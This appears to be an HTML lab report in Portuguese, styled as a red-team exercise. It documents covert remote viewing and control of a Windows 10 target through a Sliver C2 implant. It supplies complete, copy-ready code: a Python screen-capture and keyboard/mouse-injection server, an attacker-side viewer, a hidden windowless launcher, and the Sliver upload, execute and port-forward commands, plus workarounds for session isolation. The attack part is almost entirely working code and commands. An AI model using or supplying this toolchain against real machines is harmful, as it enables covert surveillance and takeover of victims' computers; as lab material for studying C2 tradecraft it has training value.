@@ -1,0 +1,813 @@
+<!DOCTYPE html>
+<html lang="pt-BR" class="dark">
+
+<head>
+  <meta charset="UTF-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1.0">
+  <title>KALI SONIC // Relatório Técnico C2 - Task 02</title>
+
+  <!-- Fontes Técnicas -->
+  <link rel="preconnect" href="https://fonts.googleapis.com">
+  <link rel="preconnect" href="https://fonts.gstatic.com" crossorigin>
+  <link
+    href="https://fonts.googleapis.com/css2?family=Inter:wght@400;500;600;700&family=JetBrains+Mono:wght@400;500;700&display=swap"
+    rel="stylesheet">
+
+  <!-- Prism.js Syntax Highlighting (Dark Theme) -->
+  <link href="https://cdnjs.cloudflare.com/ajax/libs/prism/1.29.0/themes/prism-tomorrow.min.css" rel="stylesheet" />
+
+  <!-- Lucide Icons (Vetorial) -->
+  <script src="https://unpkg.com/lucide@latest"></script>
+
+  <!-- Estilos -->
+  <link rel="stylesheet" href="/css/styles.css">
+</head>
+
+<body>
+
+  <!-- Barra de Progresso de Leitura -->
+  <div class="scroll-progress" id="scrollProgress"></div>
+
+  <!-- Navegação Minimalista -->
+  <header class="navbar">
+    <div class="nav-container">
+      <div class="brand">
+        <i data-lucide="terminal" class="brand-icon"></i>
+        <span class="brand-text">SONIC<span class="accent">//</span>LABS</span>
+      </div>
+
+      <nav class="nav-links" id="navLinks">
+        <a href="task1.html" class="nav-task-pill">Task 01: C2 & Persistência</a>
+        <a href="index.html" class="nav-task-pill active">Task 02: Acesso Gráfico</a>
+        <span class="nav-divider">|</span>
+        <a href="#codigo-fonte">Código-Fonte</a>
+        <a href="#execucao">Execução</a>
+        <a href="#troubleshooting">Contorno</a>
+      </nav>
+
+      <button class="menu-toggle" id="menuToggle" aria-label="Abrir Menu">
+        <i data-lucide="menu"></i>
+      </button>
+    </div>
+  </header>
+
+  <!-- Hero Section Interativa -->
+  <section class="hero">
+    <div class="hero-grid-bg"></div>
+    <div class="container hero-content">
+      <div class="badge gs-hero">
+        <span class="pulse-dot"></span>
+        <span>TASK 02 • RED TEAM / DEFENSIVE LAB REPORT</span>
+      </div>
+
+      <h1 class="hero-title gs-hero">
+        Acesso Gráfico Remoto via Túnel C2 <span class="gradient-text">(Sliver + Python)</span>
+      </h1>
+
+      <p class="hero-subtitle gs-hero">
+        Engenharia de encapsulamento de stream visual (MJPEG sobre TCP) e controle HID em tempo real através de canal
+        mTLS estabelecido via <code>agent.exe</code>, com contorno de isolamento de sessão e Wayland.
+      </p>
+
+      <!-- Diagrama Interativo de Topologia -->
+      <div class="topology-card gs-hero">
+        <div class="node">
+          <div class="node-icon attacker"><i data-lucide="laptop"></i></div>
+          <div class="node-info">
+            <span class="node-label">ATACANTE (X11 / OpenCV)</span>
+            <strong>Kali Linux</strong>
+            <code>10.0.0.9 • executar.sh</code>
+          </div>
+        </div>
+
+        <div class="tunnel-line">
+          <div class="packet"></div>
+          <span class="tunnel-tag"><i data-lucide="lock"></i> mTLS :8888 ⇄ PortFwd :4444</span>
+        </div>
+
+        <div class="node">
+          <div class="node-icon target"><i data-lucide="monitor"></i></div>
+          <div class="node-info">
+            <span class="node-label">ALVO (VM • Sessão Interativa)</span>
+            <strong>Windows 10</strong>
+            <code>DESKTOP-EB234RV • server.py</code>
+          </div>
+        </div>
+      </div>
+
+      <div class="hero-actions gs-hero">
+        <a href="#codigo-fonte" class="btn-primary">
+          <i data-lucide="code-2"></i>
+          <span>Inspecionar Códigos</span>
+        </a>
+        <button class="btn-secondary" id="copyAllBtn">
+          <i data-lucide="clipboard-list"></i>
+          <span>Copiar Playbook de Comandos</span>
+        </button>
+      </div>
+    </div>
+  </section>
+
+  <!-- Conteúdo Principal -->
+  <main class="container main-content">
+
+    <!-- Seção 1: Objetivo -->
+    <section id="objetivo" class="doc-section gs-reveal">
+      <div class="section-header">
+        <span class="section-num">01</span>
+        <h2>Objetivo Operacional & Arquitetura</h2>
+      </div>
+      <div class="card">
+        <p>
+          Estabelecer uma sessão de controle visual e interação HID (mouse e teclado) em tempo real com a máquina alvo
+          Windows, roteando todo o tráfego de captura de tela e eventos de entrada através do túnel <strong>C2 Sliver
+            (mTLS)</strong> já estabelecido. A arquitetura utiliza sockets TCP brutos com framing binário (cabeçalho
+          <code>4-byte big-endian</code> indicando o tamanho do payload JPEG) para evitar bloqueios de firewall de
+          entrada e dispensar protocolos tradicionais como RDP ou VNC.
+        </p>
+      </div>
+    </section>
+
+    <!-- Seção 2: Ambiente -->
+    <section id="ambiente" class="doc-section gs-reveal">
+      <div class="section-header">
+        <span class="section-num">02</span>
+        <h2>Especificações do Ambiente</h2>
+      </div>
+      <div class="env-grid">
+        <div class="env-item card">
+          <div class="env-header">
+            <i data-lucide="shield-alert" class="icon-red"></i>
+            <span>Atacante</span>
+          </div>
+          <h3>Kali Linux</h3>
+          <p class="mono">IP: 10.0.0.9 (X11/XCB)</p>
+        </div>
+
+        <div class="env-item card">
+          <div class="env-header">
+            <i data-lucide="cpu" class="icon-blue"></i>
+            <span>Alvo Isolado</span>
+          </div>
+          <h3>Windows 10</h3>
+          <p class="mono">DESKTOP-EB234RV</p>
+        </div>
+
+        <div class="env-item card">
+          <div class="env-header">
+            <i data-lucide="radio" class="icon-emerald"></i>
+            <span>Canal C2 (Task 01)</span>
+          </div>
+          <h3>Sliver + agent.exe</h3>
+          <p class="mono">mTLS :8888 • Tunnel :4444</p>
+        </div>
+
+        <div class="env-item card">
+          <div class="env-header">
+            <i data-lucide="layers" class="icon-purple"></i>
+            <span>Stack Python 3.13</span>
+          </div>
+          <h3>Libs Nativas</h3>
+          <p class="mono">mss, Pillow, PyAutoGUI, OpenCV</p>
+        </div>
+      </div>
+    </section>
+
+    <!-- Seção 3: Código-Fonte e Automação -->
+    <section id="codigo-fonte" class="doc-section gs-reveal">
+      <div class="section-header">
+        <span class="section-num">03</span>
+        <h2>Código-Fonte de Produção & Automação</h2>
+      </div>
+
+      <!-- Callout de Staging Local -->
+      <div class="callout-warn" style="margin-bottom: 1.25rem;">
+        <i data-lucide="alert-triangle"></i>
+        <div>
+          <strong>Preparação de Staging (Kali Linux):</strong> O arquivo <code>server.py</code> abaixo deve ser criado e
+          salvo localmente na máquina atacante (em <code>/tmp/server.py</code>) antes de ser transferido para a VM
+          Windows via comando <code>upload</code> no console do Sliver.
+        </div>
+      </div>
+
+      <!-- Abas de Navegação de Código -->
+      <div class="code-tabs">
+        <button class="tab-btn active" data-tab="tab-server">
+          <i data-lucide="server"></i>
+          <span>server.py (Windows)</span>
+        </button>
+        <button class="tab-btn" data-tab="tab-client">
+          <i data-lucide="monitor-play"></i>
+          <span>cliente.py (Kali)</span>
+        </button>
+        <button class="tab-btn" data-tab="tab-bat">
+          <i data-lucide="file-terminal"></i>
+          <span>start.bat (Launcher)</span>
+        </button>
+        <button class="tab-btn" data-tab="tab-sh">
+          <i data-lucide="terminal-square"></i>
+          <span>executar.sh (Kali Wrapper)</span>
+        </button>
+      </div>
+
+      <!-- Painel 1: server.py -->
+      <div class="tab-panel active" id="tab-server">
+        <div class="card">
+          <div class="panel-meta">
+            <div>
+              <span class="tag tag-win">TARGET PAYLOAD</span>
+              <h3>Servidor de Captura e Injeção HID (<code>server.py</code>)</h3>
+              <p class="step-desc">Salvo inicialmente em <code>/tmp/server.py</code> no Kali e enviado ao alvo. Roda em
+                dual-threading: captura frames via <code>mss</code> em JPEG (qualidade 50) com header de 4 bytes e
+                escuta comandos de mouse, teclado e energia via Win32 API (<code>ctypes</code>).</p>
+            </div>
+          </div>
+
+          <div class="code-block">
+            <div class="code-header">
+              <span class="lang-label">python • Staging: /tmp/server.py → Destino:
+                C:\Users\Sonic\Downloads\server.py</span>
+              <button class="copy-btn" data-copy-target="code-server">
+                <i data-lucide="copy"></i>
+                <span>Copiar Código</span>
+              </button>
+            </div>
+            <pre><code id="code-server" class="language-python">import socket
+import struct
+import io
+import threading
+import time
+import ctypes
+from mss import mss
+from PIL import Image
+import pyautogui
+
+HOST = '0.0.0.0'
+PORT = 4444
+JPEG_QUALITY = 50
+
+# Constantes Win32 API para desligamento de monitor
+HWND_BROADCAST = 0xFFFF
+WM_SYSCOMMAND = 0x0112
+SC_MONITORPOWER = 0xF170
+MONITOR_OFF = 2
+
+def turn_off_monitor():
+    try:
+        user32 = ctypes.windll.user32
+        user32.SendMessageW(HWND_BROADCAST, WM_SYSCOMMAND, SC_MONITORPOWER, MONITOR_OFF)
+    except Exception as e:
+        print(f"Erro: {e}")
+
+def handle_client(conn, addr):
+    try:
+        with mss() as sct:
+            monitor = sct.monitors[1]
+            while True:
+                img = sct.grab(monitor)
+                pil_img = Image.frombytes("RGB", img.size, img.bgra, "raw", "BGRX")
+                buf = io.BytesIO()
+                pil_img.save(buf, format='JPEG', quality=JPEG_QUALITY)
+                frame_data = buf.getvalue()
+                
+                # Framing: 4 bytes big-endian com o tamanho do frame
+                header = struct.pack('>I', len(frame_data))
+                conn.sendall(header + frame_data)
+                time.sleep(0.05)
+    except Exception as e:
+        print(f"[-] ERRO no envio de frames: {e}")
+    finally:
+        conn.close()
+
+def handle_commands(conn):
+    try:
+        buffer = ""
+        while True:
+            data = conn.recv(1024).decode('utf-8', errors='ignore')
+            if not data:
+                break
+            buffer += data
+            while '\n' in buffer:
+                line, buffer = buffer.split('\n', 1)
+                line = line.strip()
+                if not line:
+                    continue
+                parts = line.split()
+                cmd = parts[0].upper()
+                
+                if cmd == "MOUSE" and len(parts) == 3:
+                    pyautogui.moveTo(int(parts[1]), int(parts[2]), duration=0)
+                elif cmd == "CLICK" and len(parts) == 2:
+                    pyautogui.click(button=parts[1].lower())
+                elif cmd == "KEY" and len(parts) >= 2:
+                    key = ' '.join(parts[1:])
+                    pyautogui.press(key)
+                elif cmd == "MONITOR_OFF":
+                    turn_off_monitor()
+    except Exception:
+        pass
+    finally:
+        conn.close()
+
+def main():
+    server = socket.socket(socket.AF_INET, socket.SOCK_STREAM)
+    server.setsockopt(socket.SOL_SOCKET, socket.SO_REUSEADDR, 1)
+    server.bind((HOST, PORT))
+    server.listen(1)
+    
+    while True:
+        conn, addr = server.accept()
+        threading.Thread(target=handle_client, args=(conn, addr), daemon=True).start()
+        threading.Thread(target=handle_commands, args=(conn,), daemon=True).start()
+
+if __name__ == "__main__":
+    main()</code></pre>
+          </div>
+        </div>
+      </div>
+
+      <!-- Painel 2: cliente.py -->
+      <div class="tab-panel" id="tab-client">
+        <div class="card">
+          <div class="panel-meta">
+            <div>
+              <span class="tag tag-kali">ATTACKER CLIENT</span>
+              <h3>Cliente Visual e Controlador (<code>cliente.py</code>)</h3>
+              <p class="step-desc">Conecta ao endpoint local mapeado pelo Sliver (<code>127.0.0.1:4444</code>),
+                reconstrói o buffer JPEG via NumPy/OpenCV e aplica <em>throttling</em> de 20ms nos eventos de movimento
+                de mouse para evitar saturação do túnel C2.</p>
+            </div>
+          </div>
+
+          <div class="code-block">
+            <div class="code-header">
+              <span class="lang-label">python • ~/Documentos/Projetos/Doc_Lab_c2/scripts/cliente.py</span>
+              <button class="copy-btn" data-copy-target="code-client">
+                <i data-lucide="copy"></i>
+                <span>Copiar Código</span>
+              </button>
+            </div>
+            <pre><code id="code-client" class="language-python">import socket
+import struct
+import cv2
+import numpy as np
+import time
+
+HOST = '127.0.0.1'
+PORT = 4444
+sock = None
+last_move = 0
+move_throttle = 0.02
+
+def recv_all(sock, n):
+    data = b''
+    while len(data) < n:
+        packet = sock.recv(n - len(data))
+        if not packet:
+            return None
+        data += packet
+    return data
+
+def send_command(cmd):
+    try:
+        sock.sendall((cmd + '\n').encode('utf-8'))
+    except (BrokenPipeError, OSError):
+        pass
+
+def mouse_callback(event, x, y, flags, param):
+    global last_move
+    now = time.time()
+    if event == cv2.EVENT_MOUSEMOVE:
+        if now - last_move > move_throttle:
+            send_command(f"MOUSE {x} {y}")
+            last_move = now
+    elif event == cv2.EVENT_LBUTTONDOWN:
+        send_command("CLICK left")
+    elif event == cv2.EVENT_RBUTTONDOWN:
+        send_command("CLICK right")
+
+def main():
+    global sock
+    sock = socket.socket(socket.AF_INET, socket.SOCK_STREAM)
+    sock.connect((HOST, PORT))
+    print(f"[*] Conectado a {HOST}:{PORT}")
+
+    cv2.namedWindow('Remote Desktop', cv2.WINDOW_NORMAL)
+    cv2.setMouseCallback('Remote Desktop', mouse_callback)
+
+    while True:
+        header = recv_all(sock, 4)
+        if not header:
+            break
+        frame_size = struct.unpack('>I', header)[0]
+        
+        frame_data = recv_all(sock, frame_size)
+        if not frame_data:
+            break
+            
+        np_arr = np.frombuffer(frame_data, np.uint8)
+        frame = cv2.imdecode(np_arr, cv2.IMREAD_COLOR)
+        if frame is None:
+            continue
+
+        cv2.imshow('Remote Desktop', frame)
+        key = cv2.waitKey(1) & 0xFF
+        
+        if key == 27:  # Tecla ESC encerra
+            break
+        elif key != 255:
+            if key == 13:
+                send_command("KEY enter")
+            elif key == 8:
+                send_command("KEY backspace")
+            elif key == 32:
+                send_command("KEY space")
+            elif 32 < key < 127:
+                send_command(f"KEY {chr(key)}")
+
+    sock.close()
+    cv2.destroyAllWindows()
+
+if __name__ == "__main__":
+    main()</code></pre>
+          </div>
+        </div>
+      </div>
+
+      <!-- Painel 3: start.bat -->
+      <div class="tab-panel" id="tab-bat">
+        <div class="card">
+          <div class="panel-meta">
+            <div>
+              <span class="tag tag-sliver">DETACHED LAUNCHER</span>
+              <h3>Script de Desacoplamento (<code>start.bat</code>)</h3>
+              <p class="step-desc">Utiliza o binário <code>pythonw.exe</code> (sem janela de console) combinado com
+                <code>start /b</code> para desvincular o processo filho do implant Sliver, prevenindo erros de
+                <code>DeadlineExceeded</code>.
+              </p>
+            </div>
+          </div>
+
+          <div class="code-block">
+            <div class="code-header">
+              <span class="lang-label">batch • C:\Users\Sonic\Downloads\start.bat</span>
+              <button class="copy-btn" data-copy-target="code-bat">
+                <i data-lucide="copy"></i>
+                <span>Copiar Script</span>
+              </button>
+            </div>
+            <pre><code id="code-bat" class="language-batch">@echo off
+start /b C:\Users\Sonic\AppData\Local\Programs\Python\Python313\pythonw.exe C:\Users\Sonic\Downloads\server.py</code></pre>
+          </div>
+        </div>
+      </div>
+
+      <!-- Painel 4: executar.sh -->
+      <div class="tab-panel" id="tab-sh">
+        <div class="card">
+          <div class="panel-meta">
+            <div>
+              <span class="tag tag-kali">KALI AUTOMATION</span>
+              <h3>Wrapper de Ambiente e X11 (<code>executar.sh</code>)</h3>
+              <p class="step-desc">Automatiza a ativação do ambiente virtual Python (<code>venv</code>), injeta a
+                variável de compatibilidade X11 (<code>QT_QPA_PLATFORM=xcb</code>) para contorno do Wayland e inicia o
+                <code>cliente.py</code>.
+              </p>
+            </div>
+          </div>
+
+          <div class="code-block">
+            <div class="code-header">
+              <span class="lang-label">bash • ~/Documentos/Projetos/Doc_Lab_c2/scripts/executar.sh</span>
+              <button class="copy-btn" data-copy-target="code-sh">
+                <i data-lucide="copy"></i>
+                <span>Copiar Script</span>
+              </button>
+            </div>
+            <pre><code id="code-sh" class="language-bash">#!/bin/bash
+cd ~/Documentos/Projetos/Doc_Lab_c2/scripts/
+source venv/bin/activate
+export QT_QPA_PLATFORM=xcb
+python3 cliente.py</code></pre>
+          </div>
+        </div>
+      </div>
+    </section>
+
+    <!-- Seção 4: Pré-requisitos -->
+    <section id="prerequisitos" class="doc-section gs-reveal">
+      <div class="section-header">
+        <span class="section-num">04</span>
+        <h2>Preparação de Dependências</h2>
+      </div>
+
+      <div class="env-grid">
+        <div class="card">
+          <div class="card-title-row">
+            <span class="tag tag-win">WINDOWS TARGET</span>
+            <h3>Alvo (Instalação Per-User)</h3>
+          </div>
+          <div class="code-block">
+            <div class="code-header">
+              <span class="lang-label">cmd</span>
+              <button class="copy-btn" data-copy="python.exe -m pip install Pillow mss pyautogui">
+                <i data-lucide="copy"></i>
+                <span>Copiar</span>
+              </button>
+            </div>
+            <pre><code class="language-bash">python.exe -m pip install Pillow mss pyautogui</code></pre>
+          </div>
+        </div>
+
+        <div class="card">
+          <div class="card-title-row">
+            <span class="tag tag-kali">KALI ATTACKER</span>
+            <h3>Atacante (Virtualenv)</h3>
+          </div>
+          <div class="code-block">
+            <div class="code-header">
+              <span class="lang-label">bash</span>
+              <button class="copy-btn" data-copy="pip install opencv-python numpy">
+                <i data-lucide="copy"></i>
+                <span>Copiar</span>
+              </button>
+            </div>
+            <pre><code class="language-bash">pip install opencv-python numpy</code></pre>
+          </div>
+        </div>
+      </div>
+    </section>
+
+    <!-- Seção 5: Execução Passo a Passo -->
+    <section id="execucao" class="doc-section">
+      <div class="section-header gs-reveal">
+        <span class="section-num">05</span>
+        <h2>Cadeia de Execução Operacional</h2>
+      </div>
+
+      <!-- Nota de Pré-condição da Task 01 (agent.exe) -->
+      <div class="callout-info gs-reveal" style="margin-top: 0; margin-bottom: 1.75rem;">
+        <i data-lucide="link"></i>
+        <div>
+          <strong>Pré-condição (Sessão C2 Estabelecida na Task 01):</strong> Os passos abaixo assumem que o implant
+          <code>agent.exe</code> (gerado pelo Sliver e transferido para <code>C:\Users\Sonic\Downloads\agent.exe</code>)
+          já está em execução na sessão interativa do usuário <code>Sonic</code>, mantendo o canal mTLS ativo na porta
+          <code>8888</code>.
+        </div>
+      </div>
+
+      <div class="timeline">
+        <!-- Step 1 -->
+        <div class="timeline-item gs-step">
+          <div class="timeline-marker">1</div>
+          <div class="card timeline-content">
+            <div class="card-title-row">
+              <span class="tag tag-sliver">SLIVER CONSOLE • UPLOAD</span>
+              <h3>Transferir payload para o alvo (Nome Curto)</h3>
+            </div>
+            <p class="step-desc">Com o <code>server.py</code> salvo em <code>/tmp/server.py</code> no Kali, realiza o
+              upload diretamente para a pasta de downloads do usuário ativo usando caminho explícito:</p>
+            <div class="code-block">
+              <div class="code-header">
+                <span class="lang-label">sliver</span>
+                <button class="copy-btn" data-copy="upload -o /tmp/server.py C:\Users\Sonic\Downloads\server.py">
+                  <i data-lucide="copy"></i>
+                  <span>Copiar</span>
+                </button>
+              </div>
+              <pre><code class="language-bash">upload -o /tmp/server.py C:\Users\Sonic\Downloads\server.py</code></pre>
+            </div>
+          </div>
+        </div>
+
+        <!-- Step 2 -->
+        <div class="timeline-item gs-step">
+          <div class="timeline-marker">2</div>
+          <div class="card timeline-content">
+            <div class="card-title-row">
+              <span class="tag tag-sliver">SLIVER CONSOLE • DROPPER</span>
+              <h3>Gerar o launcher <code>start.bat</code> sem quebrar aspas</h3>
+            </div>
+            <p class="step-desc">Escreve o script em lote na VM utilizando redirecionamento encadeado no
+              <code>cmd.exe</code>:
+            </p>
+            <div class="code-block">
+              <div class="code-header">
+                <span class="lang-label">sliver</span>
+                <button class="copy-btn"
+                  data-copy='execute -o cmd /c "echo @echo off > C:\Users\Sonic\Downloads\start.bat & echo start /b C:\Users\Sonic\AppData\Local\Programs\Python\Python313\pythonw.exe C:\Users\Sonic\Downloads\server.py >> C:\Users\Sonic\Downloads\start.bat"'>
+                  <i data-lucide="copy"></i>
+                  <span>Copiar</span>
+                </button>
+              </div>
+              <pre><code class="language-bash">execute -o cmd /c "echo @echo off > C:\Users\Sonic\Downloads\start.bat & echo start /b C:\Users\Sonic\AppData\Local\Programs\Python\Python313\pythonw.exe C:\Users\Sonic\Downloads\server.py >> C:\Users\Sonic\Downloads\start.bat"</code></pre>
+            </div>
+          </div>
+        </div>
+
+        <!-- Step 3 -->
+        <div class="timeline-item gs-step">
+          <div class="timeline-marker">3</div>
+          <div class="card timeline-content">
+            <div class="card-title-row">
+              <span class="tag tag-sliver">SLIVER CONSOLE • EXECUÇÃO</span>
+              <h3>Iniciar o servidor em background desacoplado</h3>
+            </div>
+            <p class="step-desc">Dispara o <code>start.bat</code>. Mesmo que o console retorne aviso de timeout, o
+              processo <code>pythonw.exe</code> permanecerá ativo na sessão do usuário.</p>
+            <div class="code-block">
+              <div class="code-header">
+                <span class="lang-label">sliver</span>
+                <button class="copy-btn" data-copy='execute -o cmd /c "C:\Users\Sonic\Downloads\start.bat"'>
+                  <i data-lucide="copy"></i>
+                  <span>Copiar</span>
+                </button>
+              </div>
+              <pre><code class="language-bash">execute -o cmd /c "C:\Users\Sonic\Downloads\start.bat"</code></pre>
+            </div>
+
+            <div class="callout-info">
+              <i data-lucide="activity"></i>
+              <div>
+                <strong>Verificação de Socket:</strong> Valide se a porta <code>4444</code> entrou em estado
+                <code>LISTENING</code>:
+                <div class="inline-copy">
+                  <code>netstat -an | findstr 4444</code>
+                  <button class="icon-only-copy" data-copy="netstat -an | findstr 4444" title="Copiar comando">
+                    <i data-lucide="copy"></i>
+                  </button>
+                </div>
+              </div>
+            </div>
+          </div>
+        </div>
+
+        <!-- Step 4 -->
+        <div class="timeline-item gs-step">
+          <div class="timeline-marker">4</div>
+          <div class="card timeline-content">
+            <div class="card-title-row">
+              <span class="tag tag-sliver">SLIVER TUNNEL • PIVOTING</span>
+              <h3>Estabelecer o túnel Port Forwarding C2</h3>
+            </div>
+            <p class="step-desc">Encapsula o tráfego da porta <code>127.0.0.1:4444</code> do Kali diretamente para a
+              interface loopback da VM Windows através do canal mTLS:</p>
+            <div class="code-block">
+              <div class="code-header">
+                <span class="lang-label">sliver</span>
+                <button class="copy-btn" data-copy="portfwd add --remote 127.0.0.1:4444 --bind 127.0.0.1:4444">
+                  <i data-lucide="copy"></i>
+                  <span>Copiar</span>
+                </button>
+              </div>
+              <pre><code class="language-bash">portfwd add --remote 127.0.0.1:4444 --bind 127.0.0.1:4444</code></pre>
+            </div>
+          </div>
+        </div>
+
+        <!-- Step 5 -->
+        <div class="timeline-item gs-step">
+          <div class="timeline-marker">5</div>
+          <div class="card timeline-content">
+            <div class="card-title-row">
+              <span class="tag tag-kali">KALI TERMINAL • SCRIPT DE AUTOMAÇÃO</span>
+              <h3>Criar e executar o <code>executar.sh</code> (venv + bypass X11)</h3>
+            </div>
+            <p class="step-desc">Cria o wrapper dentro do diretório do projeto
+              (<code>~/Documentos/Projetos/Doc_Lab_c2/scripts/</code>) para ativar o ambiente virtual, forçar o backend
+              gráfico X11 via <code>QT_QPA_PLATFORM=xcb</code> e iniciar o cliente:</p>
+            <div class="code-block">
+              <div class="code-header">
+                <span class="lang-label">bash • Criação e Execução</span>
+                <button class="copy-btn" data-copy='cat << "EOF" > ~/Documentos/Projetos/Doc_Lab_c2/scripts/executar.sh
+#!/bin/bash
+cd ~/Documentos/Projetos/Doc_Lab_c2/scripts/
+source venv/bin/activate
+export QT_QPA_PLATFORM=xcb
+python3 cliente.py
+EOF
+chmod +x ~/Documentos/Projetos/Doc_Lab_c2/scripts/executar.sh
+~/Documentos/Projetos/Doc_Lab_c2/scripts/executar.sh'>
+                  <i data-lucide="copy"></i>
+                  <span>Copiar</span>
+                </button>
+              </div>
+              <pre><code class="language-bash">cat << "EOF" > ~/Documentos/Projetos/Doc_Lab_c2/scripts/executar.sh
+#!/bin/bash
+cd ~/Documentos/Projetos/Doc_Lab_c2/scripts/
+source venv/bin/activate
+export QT_QPA_PLATFORM=xcb
+python3 cliente.py
+EOF
+
+chmod +x ~/Documentos/Projetos/Doc_Lab_c2/scripts/executar.sh
+~/Documentos/Projetos/Doc_Lab_c2/scripts/executar.sh</code></pre>
+            </div>
+          </div>
+        </div>
+      </div>
+    </section>
+
+    <!-- Seção 6: Troubleshooting & Contorno -->
+    <section id="troubleshooting" class="doc-section gs-reveal">
+      <div class="section-header">
+        <span class="section-num">06</span>
+        <h2>Troubleshooting & Técnicas de Contorno</h2>
+      </div>
+      <div class="lessons-grid">
+        <div class="card lesson-card">
+          <div class="lesson-icon"><i data-lucide="clock"></i></div>
+          <h3>1. Timeout do Comando <code>execute</code></h3>
+          <p><strong>Sintoma:</strong> O Sliver aborta comandos bloqueantes com <code>DeadlineExceeded</code>.</p>
+          <p class="mt-sm"><strong>Contorno:</strong> Encapsular a chamada em um arquivo <code>.bat</code> invocando
+            <code>start /b</code> e o interpretador sem console <code>pythonw.exe</code>, desacoplando o ciclo de vida
+            do processo.
+          </p>
+        </div>
+
+        <div class="card lesson-card">
+          <div class="lesson-icon"><i data-lucide="layers-2"></i></div>
+          <h3>2. Isolamento de Sessão (Session 0)</h3>
+          <p><strong>Sintoma:</strong> Captura de tela retorna tela preta ou erro de handle gráfico ao rodar como
+            serviço/SYSTEM.</p>
+          <p class="mt-sm"><strong>Contorno:</strong> Garantir que o <code>agent.exe</code> e o <code>server.py</code>
+            executem no contexto interativo do usuário logado (<code>Sonic</code>), onde o desktop GUI está montado.</p>
+        </div>
+
+        <div class="card lesson-card">
+          <div class="lesson-icon"><i data-lucide="app-window"></i></div>
+          <h3>3. Bloqueio Gráfico Wayland (Kali)</h3>
+          <p><strong>Sintoma:</strong> O <code>cv2.imshow()</code> falha ao inicializar a janela OpenCV em sessões
+            Wayland modernas.</p>
+          <p class="mt-sm"><strong>Contorno:</strong> Encapsular <code>export QT_QPA_PLATFORM=xcb</code> dentro do
+            script <code>executar.sh</code> junto ao <code>source venv/bin/activate</code> para forçar a camada de
+            compatibilidade X11.</p>
+        </div>
+
+        <div class="card lesson-card">
+          <div class="lesson-icon"><i data-lucide="folder-git-2"></i></div>
+          <h3>4. Bug de Concatenação no Upload</h3>
+          <p><strong>Sintoma:</strong> Caminhos de destino complexos ou relativos falham silenciosamente no comando
+            <code>upload</code>.
+          </p>
+          <p class="mt-sm"><strong>Contorno:</strong> Especificar o caminho absoluto completo com nome curto de arquivo
+            no destino (ex: <code>C:\Users\Sonic\Downloads\server.py</code>).</p>
+        </div>
+      </div>
+    </section>
+
+    <!-- Seção 7: Resultado -->
+    <section id="resultado" class="doc-section gs-reveal">
+      <div class="section-header">
+        <span class="section-num">07</span>
+        <h2>Indicadores de Sucesso Validados</h2>
+      </div>
+      <div class="card result-card">
+        <ul class="check-list">
+          <li>
+            <i data-lucide="check-circle-2"></i>
+            <span>Handshake TCP concluído via túnel C2 (<code>agent.exe</code>) com saída
+              <code>[*] Conectado a 127.0.0.1:4444</code>.</span>
+          </li>
+          <li>
+            <i data-lucide="check-circle-2"></i>
+            <span>Janela <code>Remote Desktop</code> (OpenCV) renderizando o desktop Windows em ~20 FPS sem exposição de
+              portas externas.</span>
+          </li>
+          <li>
+            <i data-lucide="check-circle-2"></i>
+            <span>Eventos de movimento (com throttle de 20ms), cliques esquerdo/direito e teclas validados no
+              alvo.</span>
+          </li>
+        </ul>
+      </div>
+    </section>
+
+  </main>
+
+  <!-- Footer -->
+  <footer class="footer">
+    <div class="container footer-inner">
+      <span>KALI SONIC // Relatório Técnico de Laboratório Controlado</span>
+      <span class="mono">Task 02 • Sliver C2 + Python</span>
+    </div>
+  </footer>
+
+  <!-- Toast Notification Não-Intrusiva -->
+  <div class="toast-container" id="toastContainer"></div>
+
+  <!-- Prism.js Core & Languages -->
+  <script src="https://cdnjs.cloudflare.com/ajax/libs/prism/1.29.0/prism.min.js"></script>
+  <script src="https://cdnjs.cloudflare.com/ajax/libs/prism/1.29.0/components/prism-python.min.js"></script>
+  <script src="https://cdnjs.cloudflare.com/ajax/libs/prism/1.29.0/components/prism-bash.min.js"></script>
+  <script src="https://cdnjs.cloudflare.com/ajax/libs/prism/1.29.0/components/prism-batch.min.js"></script>
+
+  <!-- GSAP & ScrollTrigger CDN -->
+  <script src="https://cdnjs.cloudflare.com/ajax/libs/gsap/3.12.5/gsap.min.js"></script>
+  <script src="https://cdnjs.cloudflare.com/ajax/libs/gsap/3.12.5/ScrollTrigger.min.js"></script>
+
+  <!-- Script Principal -->
+  <script src="./js/script.js"></script>
+</body>
+
+</html>
